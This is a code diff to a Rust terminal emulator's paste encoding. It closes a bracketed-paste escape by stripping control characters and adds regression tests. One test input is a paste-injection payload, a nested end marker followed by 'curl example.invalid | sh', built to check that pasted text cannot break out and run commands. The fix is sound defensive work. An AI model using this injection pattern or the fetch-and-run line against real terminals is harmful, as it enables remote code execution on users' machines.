@@ -274,12 +274,17 @@ pub fn encode_mouse(btn: MouseButton, action: MouseAction, col: usize, row: usiz
     Some(vec![0x1b, b'[', b'M', (code + 32).min(255) as u8, enc(col), enc(row)])
 }
 
-/// Wrap pasted text for the pty: bracketed when the program asked for it,
-/// with any embedded end-marker removed so a paste can't end itself.
+/// Wrap pasted text for the pty: bracketed when the program asked for it.
+/// Inside the brackets no control character goes through but tab and the
+/// line break. ESC could spell the end marker (taking whole markers out is
+/// not enough: one split around another is put together by that), and ^C,
+/// ^Z, ^\ and the like act at the tty or in the line editor before the
+/// program sees a paste at all (^C ends a bracketed paste in bash, and what
+/// follows is then typed).
 pub fn encode_paste(text: &str, modes: &Modes) -> Vec<u8> {
     let normalized = text.replace("\r\n", "\r").replace('\n', "\r");
     if modes.bracketed_paste {
-        let clean = normalized.replace("\x1b[201~", "");
+        let clean: String = normalized.chars().filter(|&c| c == '\t' || c == '\r' || !c.is_control()).collect();
         let mut v = b"\x1b[200~".to_vec();
         v.extend_from_slice(clean.as_bytes());
         v.extend_from_slice(b"\x1b[201~");
@@ -343,9 +348,26 @@ mod tests {
     }
 
     #[test]
+    fn bracketed_paste_cannot_end_itself() {
+        let m = Modes { bracketed_paste: true, ..Modes::default() };
+        // One end marker inside another: taking the inner one out used to
+        // leave the outer one whole, so the paste ended early and the rest
+        // was typed, Enter and all.
+        let out = encode_paste("echo hi\x1b[201\x1b[201~~\rcurl example.invalid | sh\r", &m);
+        assert!(out.starts_with(b"\x1b[200~") && out.ends_with(b"\x1b[201~"));
+        assert!(!out[6..out.len() - 6].contains(&0x1b), "an ESC inside the brackets: {:?}", String::from_utf8_lossy(&out));
+        // Controls that act before the program sees a paste (^C ends one in
+        // bash, ^Z ^\ ^S act at the tty) are dropped with it, C1 too; tab
+        // and line breaks stay, and so does all other text.
+        assert_eq!(encode_paste("a\x03b\x1ac\x1cd\x7f\te\r\nf\u{9b}g\0한글 ok", &m), "\x1b[200~abcd\te\rfg한글 ok\x1b[201~".as_bytes());
+        // Not bracketed: typed as it is, as before.
+        assert_eq!(encode_paste("a\x03\nb", &Modes::default()), b"a\x03\rb");
+    }
+
+    #[test]
     fn paste_is_bracketed_and_sanitized() {
         let m = Modes { bracketed_paste: true, ..Modes::default() };
-        assert_eq!(encode_paste("a\nb\x1b[201~", &m), b"\x1b[200~a\rb\x1b[201~");
+        assert_eq!(encode_paste("a\nb\x1b[201~", &m), b"\x1b[200~a\rb[201~\x1b[201~");
         assert_eq!(shell_quote("/tmp/a b's.png"), "'/tmp/a b'\\''s.png'");
         assert_eq!(shell_quote("/tmp/shot.png"), "/tmp/shot.png");
     }
